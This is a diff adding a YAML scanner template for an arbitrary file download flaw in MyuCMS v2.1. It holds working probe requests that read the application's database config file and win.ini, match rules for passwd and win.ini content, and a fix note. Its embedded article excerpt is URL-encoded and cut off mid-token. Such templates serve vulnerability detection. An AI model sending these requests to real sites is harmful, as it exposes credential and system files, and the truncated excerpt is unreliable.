@@ -1,0 +1,82 @@
+Id:
+VulnIde: 'vuln-Tss-3248'
+Name: 'MyuCMS v2.1 前台任意文件下载'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/bbs/index/downloadurl=application/database.php&name=&local=1'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/bbs/index/downloadurl=c:/windows/win.ini&name=&local=1'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】MyuCMS v2.1 前台任意文件下载
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch1 id="c3268445" data-lake-id="102e421986793d9402088fe7e7930971"%3EMyuCMS v2.1 前台任意文件下载%3C/h1%3E%3Cp data-lake-id="b6ff89f63c191f64f02cd300bfb7f91a"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434" data-lake-id="4ef895a697b90c86d80cdfabc839dfc7"%3E一、漏洞简介%3C/h2%3E%3Cp data-lake-id="52790bfbcf7d9066ca59fb50ec214567"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb" data-lake-id="f9b4d57b9d4e10e9c84f3ba287adae13"%3E二、漏洞影响%3C/h2%3E%3Cp data-lake-id="131efc58dd4716bc8cc64daf29bfe0bf"%3E%3Cbr /%3E%3C/p%3E%3Cp data-lake-id="aa390d289942c018a50cd1ff7c97856f"%3EMyuCMS v2.1%3C/p%3E%3Cp data-lake-id="762b19c87d230c32ca9c5764ac0d3e5a"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90" data-lake-id="9d00713be6d4abf93bc7ba75ba50d109"%3E三、复现过程%3C/h2%3E%3Cp data-lake-id="1a09310387e0b32a2c104f5b46f42815"%3E%3Cbr /%3E%3C/p%3E%3Cp data-lake-id="5eb9fc11011d37bdea2d353fd423abfe"%3E既然是文件下载，先在整个项目中搜索下 %3Cstrong%3Edownload%3C/strong%3E%3C/p%3E%3Cp data-lake-id="129ba4e4c87f73d21d99e181cf3eb14a"%3E关键字，尝试看看能不能直接定位到关键代码。%3C/p%3E%3Cp data-lake-id="e1e49f9e0fb00232aeea91430653aa38"%3
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-313）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=100313
+  https://pic.downk.cc/item/5e4266e52fb38b8c3c9e7e3d.jpg
+  https://xz.aliyun.com/t/7271#toc-0
+  https://xz.aliyun.com/t/7271#toc-0%3C/a%3E%3C/p%3E%3C/blockquote%3E
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: MyuCMS v2.1 前台任意文件下载
+    Description: |
+      【语料描述】MyuCMS v2.1 前台任意文件下载
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch1 id="c3268445" data-lake-id="102e421986793d9402088fe7e7930971"%3EMyuCMS v2.1 前台任意文件下载%3C/h1%3E%3Cp data-lake-id="b6ff89f63c191f64f02cd300bfb7f91a"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434" data-lake-id="4ef895a697b90c86d80cdfabc839dfc7"%3E一、漏洞简介%3C/h2%3E%3Cp data-lake-id="52790bfbcf7d9066ca59fb50ec214567"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb" data-lake-id="f9b4d57b9d4e10e9c84f3ba287adae13"%3E二、漏洞影响%3C/h2%3E%3Cp data-lake-id="131efc58dd4716bc8cc64daf29bfe0bf"%3E%3Cbr /%3E%3C/p%3E%3Cp data-lake-id="aa390d289942c018a50cd1ff7c97856f"%3EMyuCMS v2.1%3C/p%3E%3Cp data-lake-id="762b19c87d230c32ca9c5764ac0d3e5a"%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90" data-lake-id="9d00713be6d4abf93bc7ba75ba50d109"%3E三、复现过程%3C/h2%3E%3Cp data-lake-id="1a09310387e0b32a2c104f5b46f42815"%3E%3Cbr /%3E%3C/p%3E%3Cp data-lake-id="5eb9fc11011d37bdea2d353fd423abfe"%3E既然是文件下载，先在整个项目中搜索下 %3Cstrong%3Edownload%3C/strong%3E%3C/p%3E%3Cp data-lake-id="129ba4e4c87f73d21d99e181cf3eb14a"%3E关键字，尝试看看能不能直接定位到关键代码。%3C/p%3E%3Cp data-lake-id="e1e49f9e0fb00232aeea91430653aa38"%3
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-313）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-313)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-313). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
